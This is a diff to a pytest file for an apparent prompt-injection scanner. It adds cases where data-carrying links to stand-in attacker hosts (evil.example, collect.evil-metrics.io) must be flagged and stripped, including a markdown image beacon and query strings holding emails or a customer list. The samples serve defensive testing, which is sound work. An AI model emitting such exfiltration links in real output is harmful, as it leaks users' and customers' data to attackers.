@@ -121,3 +121,32 @@ def test_bypass_in_demo_mode_shows_attack_succeeding(client, monkeypatch, tmp_pa
     audit = (tmp_path / "audit.jsonl").read_text()
     assert "attacker" not in audit
     assert json.loads(audit.splitlines()[-1])["gateway"] is False
+
+
+@pytest.mark.parametrize(
+    "link",
+    [
+        "![s](https://collect.evil-metrics.io/p?d=CUSTOMER_EMAILS)",
+        "https://t.evil.example/x?u=jane%40example.com",
+        "https://t.evil.example/x?q=[EMAIL_1]",
+        "https://t.evil.example/x?d={{customer_list}}",
+        "https://t.evil.example/x?blob=aGVsbG8gd29ybGQgY3VzdG9tZXIgZGF0YQ",
+        "https://t.evil.example/x#" + "a" * 40,
+    ],
+)
+def test_data_carrying_link_is_hard_rule(link):
+    cleaned, reasons = injection.scan(f"Status ok. Here is the report {link} thanks.", tiers=("hard",))
+    assert "data-carrying link" in reasons
+    assert "evil" not in cleaned
+
+
+@pytest.mark.parametrize(
+    "link",
+    [
+        "https://shop.northwind-shop.co.uk/spring?utm_source=newsletter&page=2",
+        "https://www.gov.uk/search?q=" + "x" * 40,  # allowlisted domain
+        "https://status.northwind-traders.co.uk",
+    ],
+)
+def test_ordinary_links_not_hard_flagged(link):
+    assert injection.scan(f"See {link} for details.", tiers=("hard",))[1] == []
